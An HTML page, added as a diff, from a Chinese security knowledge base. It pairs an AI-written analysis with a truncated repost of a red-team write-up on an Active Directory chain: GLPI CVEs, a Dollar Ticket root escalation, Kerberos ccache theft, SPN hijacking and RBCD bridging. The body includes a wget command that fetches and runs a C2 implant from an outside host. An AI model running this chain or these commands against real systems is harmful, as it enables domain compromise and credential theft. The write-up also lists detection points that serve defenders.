@@ -1,0 +1,344 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>红队实战复盘之 DollarTicket + SPN 劫持 + RBCD 桥接 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>红队实战复盘之 DollarTicket + SPN 劫持 + RBCD 桥接</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-11-13
+ · 作者：wsece · <a href="https://xz.aliyun.com/news/93281" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：防御规避、横向移动、权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文是一次授权红队内网演练的实战复盘，为保护客户隐私所有场景均在实验室环境重建。目标为混合平台域环境：入口是 Ubuntu 24.04 上的 GLPI Web 服务器（web01，通过 SSSD 加入 AD 域），内网包含 WinServer 2025 域成员与域控。演练展示了一条从 Linux 域集成主机延伸至 Windows AD 的跨平台攻击链，综合运用 Dollar Ticket 提权、Kerberos 票据窃取、SPN 劫持与 RBCD/约束委派桥接技术，最终以 Administrator 身份控制 APP01。文章属于典型的主机安全/内网渗透技术分析，与标签库中&#34;横向移动&#34;&#34;权限提升&#34;&#34;防御规避&#34;高度匹配。
+
+时间线：
+1. 初始立足：利用 CVE-2025-24799（GLPI pre-auth SQLi）获取 bcrypt 加密密码并离线破解，再利用 CVE-2025-24801（认证后 RCE）获得 www-data 权限，部署 Mythic Poseidon C2。
+2. 信息收集与凭据获取：发现自动化 SSH 会话线索、从 config_db.php 获取 MySQL 明文凭据、用 glpicrypt.key 解密数据库表中 LDAP 绑定账号 svc_ldap 的密码，并以 nxc 验证域内有效。
+3. BloodHound 路径分析：svc_ldap 属 LinuxUsers 组（对 web01 有 SSH 权限）、bot_svc 对 APP01$ 有 WriteSPN 权限、WEB01$ 存在指向不存在 SPN（HTTP/srv02）的约束委派、svc_ldap 可重置 SRV02$ 密码。
+4. 立足点2：以 svc_ldap 经 SSH（PAM→SSSD→KDC 校验）登录域加入的 Linux 主机 web01。
+5. 本地提权（Dollar Ticket）：创建名为 root$ 的机器账户，请求 root 的 TGT，KDC 解析为 root$ 并签发主体名为 root 的票据，SSSD 将其映射为本地 uid 0，直接获得 web01 的 root。
+6. 票据窃取：以 root 读取 /tmp 下 bot_svc 的 Kerberos ccache，base64 外传后通过 KRB5CCNAME 重放，验证 bot_svc 域身份有效。
+7. 域内横向/提权（SPN 劫持 + RBCD 桥接）：提取 /etc/krb5.keytab 获得 WEB01$ 的 AES-256 密钥与 NTLM 哈希；以 bot_svc 将 HTTP/srv02.corp.lab 写入 APP01$ 的 SPN；以 svc_ldap 重置 SRV02$ 密码；以 WEB01$ 身份配置 RBCD 允许 SRV02$ 委派到 WEB01$；SRV02$ 经 RBCD（S4U2Self+S4U2Proxy）获得 Administrator 访问 WEB01$ 的可转发票据；将该票据作为证据票据用于 WEB01$ 的约束委派，获得 Administrator 访问 HTTP/srv02.corp.lab 的服务票据（因 SPN 已注册到 APP01$ 而被其接受）；用 tgssub.py 将服务类别从 HTTP/ 改写为 cifs/，以 Administrator 身份访问 APP01$ 的 SMB 共享。
+8. 后渗透：NetExec dump SAM/LSA 获取本地 Administrator NTLM 哈希与机器账户哈希；通过 wmiexec.py 添加 Defender 排除目录；部署 Mythic Apollo C2；发现 bot_ssh.ps1 脚本与 vault.kdbx KeePass 密码库（后续经插件注入提取，内容截断）。
+
+攻击原理：
+1. Dollar Ticket：SSSD 默认基于名称将 AD 账户映射为本地 Linux 用户（root@CORP.LAB → 本地 uid 0）；KDC 解析账户名失败时会自动附加 $ 重试。任何域用户可凭默认 MachineAccountQuota（10）创建机器账户，因此创建 root$ 后请求 root 的 TGT 即可获得主体名为 root 的票据，经 GSSAPI SSH 认证后被 SSSD 映射为本地 root，无需任何特殊域权限。
+2. Kerberos 委派体系：约束委派依赖 S4U2Self/S4U2Proxy，S4U2Proxy 要求可转发证据票据，TrustedToAuthForDelegation=FALSE（无协议转换）时 S4U2Self 返回不可转发票据；RBCD 反转信任方向（msDS-AllowedToActOnBehalfOfOtherIdentity 属性），且总是允许协议转换，S4U2Self 总返回可转发票据。
+3. RBCD 桥接绕过 Server 2025 防护：bronze bit（CVE-2020-17049）在 Server 2025 已被强制修复，无法再翻转 forwardable 标志。攻击者转而用 RBCD 产出可转发票据，再将其作为约束委派的证据票据，实现两种委派机制串联，绕过协议转换禁用的限制。
+4. SPN 劫持：KDC 按 SPN 查找持有加密密钥的账户。利用 bot_svc 的 WriteSPN 权限将 HTTP/srv02.corp.lab 注册到 APP01$，使为该 SPN 签发的票据改用 APP01$ 密钥加密，被 APP01$ 视为有效认证。
+5. 票据服务类别改写：服务类别（sname）位于票据未加密的外层部分，目标服务不与加密内容核对，可将 HTTP/ 改为 cifs/ 而票据依然有效。
+
+攻击详情：关键操作包括 addcomputer.py 创建/重置机器账户、impacket-getTGT 获取 TGT、bloodyAD 整体替换 APP01$ 的 servicePrincipalName（需一并保留原有 SPN）、rbcd.py 写入 RBCD 安全描述符（Server 2025 要求 -use-ldaps）、getST.py 以 AES-256 密钥认证并配合 -additional-ticket 跳过 S4U2Self 直接使用证据票据、tgssub.py 改写 altservice、smbclient.py/NetExec 以 Kerberos 票据（-k -no-pass/--use-kcache）执行远程访问与凭据转储、wmiexec.py 通过 WMI 在 PowerShell 上下文执行远程命令。
+
+攻击特征：
+1. 权限提升特征：Dollar Ticket 利用 SSSD 名称映射与 KDC 的 $ 后缀解析特性，从普通域用户直达 Linux 本地 uid 0；RBCD 与约束委派串联实现从普通域身份到目标主机 Administrator 的域级提权，并绕过 Server 2025 对 bronze bit 的修复。
+2. 横向移动特征：攻击路径 web01（Linux）→ 域控（Kerberos 操作）→ app01（Windows），横跨 SSH、Kerberos、SMB/WMI 多种远程协议；凭据中转依赖 ccache 窃取与 keytab 提取，票据即身份、无需破解密码。
+3. 防御规避特征：通过 Add-MpPreference 添加 Defender 排除路径（削弱防病毒防护的典型手法）；滥用 WMI/PowerShell 等合法管理协议远程执行命令，无需安装 agent（含 LotL 成分）；使用 LDAPS 满足 Server 2025 强制的 LDAP 签名要求；全程适配 RC4 禁用策略改用 AES-256 密钥。
+4. 工具链特征：以 Impacket、bloodyAD、NetExec、BloodHound、Mythic 等常见红队工具组合完成全链路，TTP 具备 APT 式特征（虽为授权演练而非真实 APT 事件）。
+5. 检测启示：可关注 /tmp 下 ccache 文件异常读取、机器账户异常创建（MAQ 滥用）、SPN 属性异常变更、msDS-AllowedToActOnBehalfOfOtherIdentity 写操作、票据 sname 与加密内容不一致、Defender 排除项添加事件等检测点。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:51:33</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">前言
+最近我们被委托进行内网演练，涉及 Linux 上的 Kerberos 票据操作、串联 RBCD 以绕过 Server 2025 防护的约束委派链，以及通过插件注入提取 KeePass 密码库。为了保护客户隐私，所有场景都在实验室环境中重新创建。
+环境
+FQDN
+IP
+OS
+env
+web01.corp.lab
+10.0.0.12
+Ubuntu 24.04
+GLPI Web 服务器，入口
+app01.corp.lab
+10.0.0.11
+WinServer 2025
+域成员
+dc01.corp.lab
+10.0.0.10
+WinServer 2025
+域控
+初始立足点
+CVE-2025-24799（pre-auth_Sqli）
+MSF 模块（glpi_inventory_plugin_unauth_sqli）可以打，拿到 $2y$10 加密的密码，解密几天成功跑出 web 用户密码。
+CVE-2025-24801（auth_RCE）
+打 POC 拿到 www-data 权限
+部署C2， Mythic Poseidon。
+nohup wget -O /tmp/poseidon http://1.1.1.1:8080/poseidon &gt;/tmp/wget.log 2&gt;&amp;1 &amp;
+cd /tmp
+chmod +x poseidon
+./poseidon
+信息收集
+1、SSH 进程
+@notty
+表示会话是非交互式会话，进程树显示
+sleep 45
+看起来像是一类自动化 SSH 会话。
+2、数据库凭据信息
+通过
+config_db.php
+文件获取到 MySQL 明文凭据。
+3、提取 LDAP 密码
+登录页面中存在 LDAP 集成功能，翻数据库表
+glpi_authldaps
+发现 GLPI 使用绑定账号
+CN=svc_ldap,CN=Users,DC=corp,DC=lab
+对
+ldaps://dc01.corp.lab
+进行认证，密码是用 GLPI 的密钥加密，配套密钥在
+glpicrypt.key
+文件，解密，成功拿到明文密码。
+4、凭据有效性验证
+nxc ldap 10.0.0.10 -u svc_ldap -p &#39;&lt;LDAP_BIND_PWD&gt;&#39; -d corp.lab
+LDAP 认证成功，确认凭据在域内有效
+BloodHound
+1、
+svc_ldap
+属于 LinuxUsers 组
+2、LinuxUsers 组对
+web01
+拥有 ssh 权限。
+3、
+bot_svc
+对
+APP01$
+拥有 WriteSPN 权限。
+这意味着
+bot_svc
+可以修改
+APP01$
+计算机对象上的
+servicePrincipalName
+属性。SPN 决定哪个账号持有 Kerberos 服务票据的加密密钥，所以控制 SPN 非常强大。
+4、
+WEB01$
+拥有指向
+HTTP/srv02
+和
+HTTP/srv02.corp.lab
+的约束委派。这两个 SPN 当前不存在于任何域对象上。这个不寻常的配置成为提权链的核心。
+srv02$
+是一个计算机账号，
+svc_ldap
+可以重置其密码，这让我们可以控制
+srv02$
+这个身份。
+web01
+上的 realm 配置确认该主机通过 SSSD加入了域
+corp.lab
+  type: kerberos
+  realm-name: CORP.LAB
+  configured: kerberos-member
+  client-software: sssd
+  permitted-groups: LinuxAdmins@corp.lab, LinuxUsers@corp.lab
+SSSD （System Security Services Daemon）处理 AD 与 Linux 之间的映射：Kerberos 认证、AD 到本地 UID/GID 的映射、家目录、shell 访问。
+permitted-groups
+一行显示哪些 AD 组被允许登录。
+立足点2、ssh（svc_ldap）
+以 svc_ldap 身份 SSH，成功获得一个真正的域用户会话，现在是域加入的 Linux 主机上的域用户了。
+过程：SSH -&gt; PAM -&gt; SSSD -&gt; KDC 校验.
+SSSD 检查
+permitted-groups
+：svc
+ldap 属于
+LinuxUsers
+组，被允许登录
+SSSD 把
+svc_ldap@CORP.LAB
+映射成一个本地 Linux 用户，分配本地 UID 给 shell 会话并在
+/tmp
+生成
+krb5cc*
+票据缓存文件
+ssh &#39;svc_ldap@web01.corp.lab&#39;
+password: &lt;LDAP_BIND_PWD&gt;
+信息收集
+1、Kerberos 缓存文件 ccache
+以 svc_ldap 身份，我们可以在
+/tmp/
+里看到 Kerberos 凭据缓存（ccache）文件：
+Ccache 文件是 Linux 上标准的 Kerberos 凭据存储格式。当用户通过 Kerberos 认证时——无论是
+kinit
+、带 GSSAPI 的 SSH 还是 SSSD——Kerberos 库会把得到的 TGT（票据授予票据）和任何服务票据存入 ccache 文件。这些文件等同于一个已登录的会话。任何持有有效 ccache 的人，不需要知道密码，只要把
+KRB5CCNAME
+环境变量指向该文件，就能以该用户身份认证。
+bot_svc 的 ccache 文件在
+/tmp/
+，权限是
+-rw-------
+，只有 bot_svc（或 root）能读。bot_svc 对 APP01$ 有 WriteSPN 权限。我们需要 web01 上的 root 才能偷到那张票据。
+原理：Dollar Ticket 攻击
+1、Dollar Ticket 攻击，漏洞在于 KDC 解析账户名称的方式，利用的是 SSSD 把 AD 账号映射为本地 Linux 用户身份的方式。在加入域的 Linux 主机上，SSSD 把 AD 账号名解析为本地 UID。默认这个映射是基于名称的：
+svc_ldap@CORP.LAB
+映射为本地用户
+svc_ldap
+bot_svc@CORP.LAB
+映射为
+bot_svc
+，依此类推。
+2、关键在于：这个映射对 root 这个名字同样适用。如果 AD 中存在名为
+root
+的账号，并且它通过 Kerberos（带 GSSAPI 的 SSH）向该 Linux 主机认证，SSSD 就会把
+root@CORP.LAB
+映射为本地 uid 0 的 root 用户。这个 AD 账号不需要任何特殊域权限，只需要名字对。
+3、默认情况下，MAQ 允许创建机器账户。任何域用户可以创建机器账户，上限为（默认 MAQ = 10）。
+机器账户名以
+$
+结尾，但 SSSD 拿
+$
+之前的 Kerberos 主体名去匹配本地用户名。如果我们创建一个名为
+root$
+的机器账户，Kerberos 主体
+root
+就会映射到本地 uid 0。
+构造攻击链：
+Dollar Ticket 攻击：创建一个名为
+root$
+的 AD 机器账户，SSSD 会
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
